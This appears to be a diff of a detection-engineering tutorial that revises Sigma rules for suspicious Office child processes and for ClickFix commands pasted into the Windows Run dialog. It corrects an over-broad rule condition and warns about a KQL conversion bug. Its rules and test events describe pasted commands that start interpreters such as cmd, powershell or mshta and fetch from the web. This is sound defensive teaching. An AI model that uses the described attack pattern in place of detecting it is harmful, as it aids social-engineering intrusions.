+Sigma values are case-insensitive, so `\winword.exe` matches `WINWORD.EXE`, and the ES|QL output keeps that by wrapping the field in `to_lower`. The rule is still a narrow copy of SigmaHQ's [Suspicious Microsoft Office Child Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_office_susp_child_processes.yml), which also lists `msdt.exe`, the child Follina used, so adopt the maintained rule instead.
 
 ## A rule that matches too much
 
-ClickFix pages trick a user into pasting a command into the Run dialog, and Windows records it under the `RunMRU` key. Microsoft's [ClickFix analysis](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/) describes those entries, and its [hunting query](https://github.com/Azure/Azure-Sentinel/blob/master/Hunting%20Queries/Microsoft%20365%20Defender/Execution/ClickFixRunDialogAndFileFixExecution.yaml) notes that entries such as `mshta\1` are benign. The community rule below fires on far more than ClickFix, which makes it the opposite problem from the Office rule.
+ClickFix pages trick a user into pasting a command into the Run dialog, and Windows records it under the `RunMRU` key. Microsoft's [ClickFix analysis](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/) describes those entries, and its [hunting query](https://github.com/Azure/Azure-Sentinel/blob/master/Hunting%20Queries/Microsoft%20365%20Defender/Execution/ClickFixRunDialogAndFileFixExecution.yaml) notes that entries such as `mshta\1` are benign. This community rule fires on far more than ClickFix.
 
 ```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="9-21"
 title: ClickFix command pasted into Run dialog
@@ -415,13 +614,11 @@ level: high
 ]
 ```
 
-Typing `cmd` or `powershell` fires it, and so does opening an intranet page. The installer event does not touch `RunMRU`, yet it matches because its value contains `cmd`. In production you'd disable a rule like this within a week, and its real detections would go with it.
-
-Before reading on, try to fix the rule so both ClickFix events match and the four benign events do not. Read the condition, then decide which combination of selections describes a pasted payload in your events.
+Typing `cmd` fires it, and so do an intranet link and an installer that writes outside `RunMRU`. You'd disable it within a week, real detections included. Before reading on, try to fix the rule so both ClickFix events match and the four benign events don't. Read the condition, then decide which combination of selections describes a pasted payload.
 
 ## Fixing the condition
 
-`1 of selection_*` lets any selection match alone, when you want all three, a `RunMRU` entry that starts an interpreter and fetches from the web.
+`1 of selection_*` lets any selection match alone, when you want all three: a `RunMRU` entry that starts an interpreter and fetches from the web.
 
 ```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="10,21"
 title: ClickFix command pasted into Run dialog
@@ -459,8 +656,6 @@ level: high
   {"_expect": false, "_note": "An app installer registers a URL handler that starts cmd", "TargetObject": "HKLM\\SOFTWARE\\Classes\\contoso\\shell\\open\\command\\(Default)", "Details": "\"C:\\Windows\\System32\\cmd.exe\" /c start \"\" \"C:\\Program Files\\Contoso\\app.exe\" \"%1\""}
 ]
 ```
-
-All six events now behave as expected, and the `OR` between groups in the converted queries is now `AND`. The `falsepositives` entry now matches what the rule does, too.
 
 > [!WARNING] Trailing backslashes in registry paths
 > The fix also drops the trailing backslash after `RunMRU`. Put it back on line 10 and select the KQL target. With pysigma-backend-kusto 1.0.1 and `microsoft_xdr`, the clause becomes `RegistryKey endswith "\\Explorer\\RunMRU*"` with a literal asterisk, which matches nothing. The test events still pass because they run against the Sigma rule. SigmaHQ's [ClickFix registry rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_potential_clickfix_execution.yml) has the same problem, so read the converted query for every target you deploy.
@@ -507,3 +702,14 @@ All six events now behave as expected, and the `OR` between groups in the conver
 - [SigmaHQ: Potentially Suspicious Command Executed Via Run Dialog Box](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_runmru_susp_command_execution.yml)
 - [Nextron Systems: How to Write Sigma Rules](https://www.nextron-systems.com/2018/02/10/write-sigma-rules/)
 - [SigmaHQ: known false positives on baseline logs](https://github.com/SigmaHQ/sigma/blob/master/.github/workflows/known-FPs.csv)
+- [SigmaHQ rule conventions](https://github.com/SigmaHQ/sigma-specification/blob/main/sigmahq/sigmahq-rule-convention.md)
+- [SigmaHQ deprecated rules summary](https://github.com/SigmaHQ/sigma/blob/master/deprecated/deprecated.csv)
+- [SigmaHQ promotion script](https://github.com/SigmaHQ/sigma/blob/master/tests/promote_rules_status.py)
+- [SigmaHQ regression tests](https://github.com/SigmaHQ/sigma/blob/master/regression_data/README.md)
+- [sigma-cli](https://github.com/SigmaHQ/sigma-cli)
+- [NCC Group: Detecting Rclone](https://www.nccgroup.com/research/detecting-rclone-an-effective-tool-for-exfiltration/)
+- [SigmaHQ: PUA - Rclone Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_pua_rclone_execution.yml)
+- [Detection Engineering Maturity Matrix (Kyle Bailey)](https://github.com/k-bailey/detection-engineering-maturity-matrix)
+- [Splunk attack_data](https://github.com/splunk/attack_data)
+- [Elastic: Rolling your own Detections as Code with Elastic Security](https://www.elastic.co/blog/detections-as-code-elastic-security)
+- [Elastic Security Labs: Detections as Code timeline and new features](https://www.elastic.co/security-labs/detection-as-code-timeline-and-new-features)
